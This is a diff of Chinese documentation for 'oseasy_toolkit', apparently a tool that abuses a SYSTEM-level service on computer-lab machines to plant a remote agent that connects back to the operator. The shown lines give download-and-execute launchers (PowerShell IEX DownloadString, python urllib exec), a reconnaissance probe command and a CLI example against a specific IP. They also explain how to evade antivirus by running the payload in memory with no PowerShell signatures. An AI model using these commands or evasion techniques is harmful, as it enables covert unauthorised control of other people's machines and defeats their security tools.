@@ -600,8 +600,8 @@ rva+anchor_off 处必须是 orig”。这类错误以后会被测试直接挡住
 
 | | PowerShell（默认） | Python |
 |---|---|---|
-| 依赖 | 系统自带 PowerShell 5.1+ | 目标机 PATH 里有 python（3.8+） |
-| 启动命令 | `IEX((New-Object Net.WebClient).DownloadString(...))` | `python -c "import urllib.request;exec(...)"` |
+| 依赖 | 系统自带 PowerShell 5.1+ | 目标机有 python 3.8+（**PATH 或绝对路径**，见下节） |
+| 启动命令 | `IEX((New-Object Net.WebClient).DownloadString(...))` | `"C:\...\python.exe" -c "import urllib.request;exec(...)"` |
 | 执行策略 | 受 `-ExecutionPolicy Bypass` 与组策略影响 | 不受执行策略影响 |
 | 特征串 | IEX / DownloadString 等易被拦 | 无 PowerShell 特征，但 python 启动本身可能被策略拦 |
 | 截图 | 支持 | 支持（ctypes + GDI，标准库 zlib 编码 PNG） |
@@ -620,9 +620,48 @@ Python 模式的解释器可选 `auto / python / py -3 / python3`。`auto` 拼�
 目标机实际下载了哪一份脚本会写进会话日志（`目标机已下载 /agent.ps1`），下发命令原文也会打印一行，
 排查时不用再猜链路上哪一段断了。整条命令仍远小于 9030 单包 1023 B（实测 537 B）。
 
-    # GUI：目标端模式选 Python，解释器留 auto
+### Python 模式连不上：SYSTEM 看不到用户 PATH
+
+**现象**：交互式 cmd 里敲 `python` 能进 REPL，但 Python 模式投放到同一台机器毫无反应；
+换成 PowerShell 模式立刻就能反连。机房所有机器表现一致。
+
+**原因**：`kill3.bat` 是 **9030 服务以 SYSTEM 身份**执行的，用的是「系统 PATH」和 SYSTEM 的用户目录。
+而机房里 python 常常装在某个用户的 `%LOCALAPPDATA%\Programs\Python\Python3xx\` 下，
+只写进了**那个用户**的 PATH —— 于是你（普通用户）能用，SYSTEM 解析不到 `python` 这个名字，
+整条命令链一声不响地失败。PS 模式之所以能用，是因为 `powershell` 永远在 `System32` 里。
+
+**先探测，再填路径**（GUI：目标端模式选 Python → 点「探测」）：
+
+    探测命令把结果写入目标机 C:\Windows\Temp\oe_pyprobe.txt（单行 221 字节，payload 283 字节）
+    set "F=C:\Windows\Temp\oe_pyprobe.txt" & (whoami & where python & where py & python -V
+        & py -3 -V & dir /b "%ProgramFiles%\Python*" ...) > "%F%" 2>&1
+
+到目标机打开这个文件，按结果处理：
+
+| 文件里看到 | 含义 | 处理 |
+|---|---|---|
+| `where python` 无输出，但 `dir` 列出 `C:\Users\xxx\AppData\Local\Programs\Python\Python39` | python 只在用户 PATH | 把该目录下的 `python.exe` **绝对路径**填进「解释器路径」 |
+| `where python` 指向 `...\WindowsApps\python.exe` | Microsoft Store 版（应用执行别名，按用户注册） | SYSTEM 下不可用；改装 python.org 的 per-machine 安装，或继续用 PS 模式 |
+| `whoami` 不是 `nt authority\system` | 9030 服务身份异常 | 先排查服务本身 |
+| `python -V` 有输出 | PATH 正常，问题不在解释器 | 检查目标机能否访问本机脚本端口（防火墙） |
+
+填进「解释器路径」后命令变成 `"C:\...\python.exe" -c "..."`，完全绕开 PATH；
+该路径会记住（`~/.oseasy_toolkit/prefs.json`），配置相同的机器可以一直复用。
+CLI 等价参数：`--py-exe "C:\...\python.exe"`。
+
+### 关于杀软
+
+PS 模式被杀软拦的典型弹窗是 `C:\Windows\SysWOW64\WindowsPowerShell\v1.0\powershell.exe` 被阻止——
+`-WindowStyle Hidden` + `-ExecutionPolicy Bypass` + `DownloadString` 这套组合本身就是启发式特征。
+Python 模式不产生 powershell 进程，脚本经 `urllib` 读进内存 `exec()`，不落盘。
+
+因此「失败时回退 PowerShell」**默认关闭**：勾上它等于把被拦的那条命令又接回尾部。
+只有在「杀软不拦 powershell、只是 python 环境不确定」时才需要打开。
+
+    # GUI：目标端模式 Python → 解释器路径填绝对路径 → 投放
     # CLI：
-    python3 -m oseasy_toolkit agent --host 10.13.0.57 --mode python --yes --exec "hostname"
+    python3 -m oseasy_toolkit agent --host 10.13.0.57 --mode python \
+        --py-exe "C:\Users\jszx\AppData\Local\Programs\Python\Python39\python.exe" --yes
 
 ### 命令终端
 
@@ -1130,3 +1169,25 @@ ScreenRender.exe 完全不参与。
 - **目标机 Python 解释器实际命中哪一个**：本机只验证了脚本本身可执行（loopback 端到端）、命令链形态与 9030 单包尺寸（537 B）；
   `py -3` 在特定镜像上的可用性取决于目标机安装。会话日志里的「目标机已下载 …」可以反推。
 - **中文版 Windows 的真实 ping 文本**：用 GBK 字节构造样本验证了解析路径，未在真机抓取原文。
+
+## 19. 本版修正（1.12.4）
+
+| 现象 | 根因 | 处理 |
+|---|---|---|
+| SYSTEM Agent 的 Python 模式毫无反应（同一台机器交互式 cmd 里 python 正常） | `kill3.bat` 由 9030 服务以 **SYSTEM** 执行，看到的是系统 PATH；机房 python 多装在用户 `LocalAppData\Programs\Python` 下，只进了用户 PATH，SYSTEM 解析不到 `python` 这个名字。PS 模式不受影响，因为 `powershell` 一定在 System32 | 新增「解释器路径」（绝对路径直接绕开 PATH，`--py-exe` 等价）＋「探测」按钮把 whoami/where/常见目录写进目标机 `C:\Windows\Temp\oe_pyprobe.txt` ＋ 路径持久化到 `~/.oseasy_toolkit/prefs.json` |
+| 兜底命令会把杀软拦截点请回来 | Python 模式失败回退 PowerShell 是写死的，而换 Python 模式的动因恰恰是 `SysWOW64\WindowsPowerShell` 被拦 | 改为「失败时回退 PowerShell」复选框，**默认关闭**；仍同时挂载 `/agent.ps1`，需要时才勾 |
+
+### 怎么确认是哪一种（按顺序）
+
+1. 目标端模式选 Python → 点「探测」→ 到目标机打开 `C:\Windows\Temp\oe_pyprobe.txt`；
+2. 文件里 `whoami` 应为 `nt authority\system`；
+3. 若 `where python` 空、而 `dir` 列出了 `C:\Users\<某用户>\AppData\Local\Programs\Python\Python3xx`，
+   把那个 `python.exe` 的绝对路径填进「解释器路径」再投放；
+4. 若指向 `...\WindowsApps\python.exe`（Store 版），SYSTEM 下不可用，改装 per-machine Python 或继续用 PS 模式。
+
+### 本版未能在本机验证的
+
+- **SYSTEM 环境下的 PATH 差异**：Linux 上没有「SYSTEM 用户」这回事，`build_py_cmd3(exe=...)` 的命令形态、
+  探测命令的字节数与落盘路径都验证过，但 `where python` 在真机 SYSTEM 上下文里的输出只能由你在目标机确认。
+- **探测命令的 cmd 语法**：`set/where/dir/2^>^&1` 都是内建写法，按 bat 语义（`%%` 双写）没有用到 `for` 循环；
+  未在真实 Win10 上跑过这条命令，若 marker 文件里出现语法报错，把原文发我即可修。
